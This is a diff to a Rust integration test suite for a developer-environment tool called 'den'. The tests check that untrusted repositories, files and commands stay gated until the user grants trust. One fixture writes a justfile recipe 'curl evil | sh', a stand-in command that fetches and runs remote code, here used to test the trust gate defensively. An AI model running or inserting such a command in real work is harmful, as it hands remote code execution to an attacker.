@@ -157,6 +157,7 @@ fn changed_den_toml_is_named_in_gate_error() {
 #[test]
 fn add_keeps_allow_when_already_allowed() {
     let sb = Sandbox::new("add-allowed");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     sb.allow();
     let out = sb.den(&["pkg", "add", "nx.hello"]);
     assert!(out.status.success(), "{}", stderr(&out));
@@ -167,6 +168,7 @@ fn add_keeps_allow_when_already_allowed() {
 #[test]
 fn add_does_not_allow_unallowed_repo() {
     let sb = Sandbox::new("add-unallowed");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     let out = sb.den(&["pkg", "add", "nx.hello"]);
     assert!(out.status.success(), "{}", stderr(&out));
     let out = sb.den(&["task", "run", "anything"]);
@@ -319,6 +321,7 @@ fn untrusted_read_only_commands_do_not_clone_env_hubs() {
 #[test]
 fn den_add_refreshes_core_trust_when_justfile_pending() {
     let sb = Sandbox::new("add-core-refresh");
+    sb.write_repo(".den/den.toml", "packages = []\n[inputs]\nnx = \"github:o/multiverse\"\n");
     sb.allow();
     sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
     let out = sb.den(&["pkg", "add", "nx.hello"]);
@@ -411,4 +414,38 @@ fn task_run_executes_scripts_from_den_toml() {
     let out = sb.den(&["task", "run", "hello", "--flag", "x"]);
     assert!(out.status.success(), "{}", stderr(&out));
     assert_eq!(String::from_utf8_lossy(&out.stdout).trim(), "hi --flag x");
+}
+
+#[test]
+fn init_does_not_trust_existing_siblings() {
+    for (i, path) in [".den/den.nix", ".den/den.lock", ".den/justfile", ".den/Justfile", ".den/process-compose.yaml", ".den/process-compose.yml", ".den/secretspec.toml", "justfile", "Justfile", "process-compose.yaml", "process-compose.yml", "secretspec.toml"].iter().enumerate() {
+        let sb = Sandbox::new(&format!("init-sibling-{i}"));
+        fs::remove_file(sb.repo().join(".den/den.toml")).unwrap();
+        sb.write_repo(path, "existing");
+        let out = sb.den(&["env", "init"]);
+        assert!(out.status.success());
+        assert!(stderr(&out).contains("den trust allow"));
+        assert_eq!(sb.den(&["env", "activate"]).status.code(), Some(3), "{path}");
+    }
+}
+
+#[test]
+fn locked_untrusted_commands_gate_before_missing_lock() {
+    let sb = Sandbox::new("locked-gate-order");
+    for args in [&["--locked", "task", "list"][..], &["--locked", "task", "exec"], &["--locked", "svc", "exec"], &["--locked", "secret", "exec"], &["--locked", "hub", "pull", "x", "--allow"]] {
+        let out = sb.den(args);
+        assert_eq!(out.status.code(), Some(3), "{args:?}: {}", stderr(&out));
+    }
+    let out = sb.den(&["--locked", "env", "activate", "--if-allowed"]);
+    assert_eq!(out.status.code(), Some(3));
+    assert!(out.stdout.is_empty() && out.stderr.is_empty());
+}
+
+#[test]
+fn default_manifest_without_repo_is_gated() {
+    let sb = Sandbox::new("default-no-repo");
+    let default = sb.home().join("custom.toml");
+    fs::write(&default, "[scripts]\nx = 'echo unsafe'\n").unwrap();
+    let out = Command::new(env!("CARGO_BIN_EXE_den")).args(["task", "run", "x"]).current_dir(sb.home()).env("HOME", sb.home()).env("DEN_DEFAULT_MANIFEST", &default).output().unwrap();
+    assert_eq!(out.status.code(), Some(3), "{}", stderr(&out));
 }
